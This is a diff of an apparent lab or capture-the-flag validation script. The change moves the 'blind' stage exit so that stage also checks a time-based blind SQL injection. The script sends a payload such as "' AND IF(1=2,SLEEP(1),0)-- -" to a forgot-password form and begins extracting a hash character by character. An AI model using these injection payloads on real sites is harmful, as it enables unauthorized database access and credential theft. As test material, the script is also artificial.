@@ -125,10 +125,6 @@ db_flag = extract_ascii(
 assert db_flag == EXPECTED_DB, ("database Flag mismatch", db_flag)
 assert re.fullmatch(r"TTP\{[a-z2-7]{16}\}", db_flag)
 print("PASS: extracted the exact version-baked Flag from the real admin_users.remember_token field", flush=True)
-if STAGE == "blind":
-    print("PASS: Blind Recovery completed from a fresh target instance", flush=True)
-    raise SystemExit(0)
-
 # Time-based blind SQLi is a separate assertion, not inferred from the boolean
 # response test. The true predicate must cause a real MySQL SLEEP() delay.
 start = time.monotonic()
@@ -139,6 +135,9 @@ post_forgot(email + "' AND IF(1=2,SLEEP(1),0)-- -", csrf)
 false_delay = time.monotonic() - start
 assert true_delay - false_delay >= 0.8, (true_delay, false_delay)
 print("PASS: genuine MySQL time-based blind condition produces a measurable SLEEP delay", flush=True)
+if STAGE == "blind":
+    print("PASS: Blind Recovery completed from a fresh target instance", flush=True)
+    raise SystemExit(0)
 
 hash_chars = []
 for position in range(1, 61):
